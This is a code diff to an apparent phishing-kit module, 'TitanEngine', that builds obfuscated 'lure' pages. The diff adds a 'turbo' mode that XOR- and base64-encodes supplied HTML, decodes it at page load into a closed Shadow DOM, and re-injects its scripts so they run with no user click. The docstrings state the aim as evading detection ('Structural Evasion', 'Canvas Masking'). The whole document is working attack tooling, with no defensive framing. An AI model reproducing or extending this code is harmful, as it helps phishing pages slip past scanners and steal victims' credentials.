@@ -13,10 +13,13 @@ class TitanEngine:
         """XOR encoding for TITAN payloads."""
         return "".join([chr(ord(c) ^ ord(self.xor_key[i % len(self.xor_key)])) for i, c in enumerate(data)])
 
-    def generate_titan_lure(self, html: str) -> str:
+    def generate_titan_lure(self, html: str, render_turbo: bool = False) -> str:
         """
         Generates the TITAN-tier lure with Closed Shadow DOM and Canvas Masking.
         """
+        if render_turbo:
+            return self._generate_turbo_titan_lure(html)
+            
         logging.info("[*] TITAN: Generating Structural Evasion Lure...")
         
         encoded_payload = base64.b64encode(self._xor_encode(html).encode()).decode()
@@ -111,6 +114,56 @@ class TitanEngine:
                 }});
             }}, 500);
         }});
+    }})();
+    </script>
+</body>
+</html>
+"""
+
+    def _generate_turbo_titan_lure(self, html: str) -> str:
+        """High-performance Shadow DOM lure with zero-click activation."""
+        encoded_payload = base64.b64encode(self._xor_encode(html).encode()).decode()
+        return f"""
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Working...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>body, html {{ margin: 0; padding: 0; width: 100%; height: 100%; background: #000; overflow: hidden; }}</style>
+</head>
+<body>
+    <div id="t-container"></div>
+    <script>
+    (function() {{
+        const key = "{self.xor_key}";
+        const payload = "{encoded_payload}";
+        const container = document.getElementById('t-container');
+        
+        // APEX TURBO: Instant Shadow Activation
+        const run = () => {{
+            try {{
+                const shadow = container.attachShadow({{ mode: 'closed' }});
+                const d = atob(payload);
+                const h = d.split('').map((c, i) => String.fromCharCode(c.charCodeAt(0) ^ key.charCodeAt(i % key.length))).join('');
+                const t = document.createElement('div');
+                t.innerHTML = h;
+                shadow.appendChild(t);
+                
+                // Execute Scripts
+                t.querySelectorAll('script').forEach(s => {{
+                    const ns = document.createElement('script');
+                    Array.from(s.attributes).forEach(a => ns.setAttribute(a.name, a.value));
+                    ns.appendChild(document.createTextNode(s.innerHTML));
+                    shadow.appendChild(ns);
+                }});
+            }} catch(e) {{ console.error("TITAN_TURBO_FAIL", e); }}
+        }};
+
+        if (window.requestIdleCallback) {{
+            requestIdleCallback(run);
+        }} else {{
+            setTimeout(run, 0);
+        }}
     }})();
     </script>
 </body>
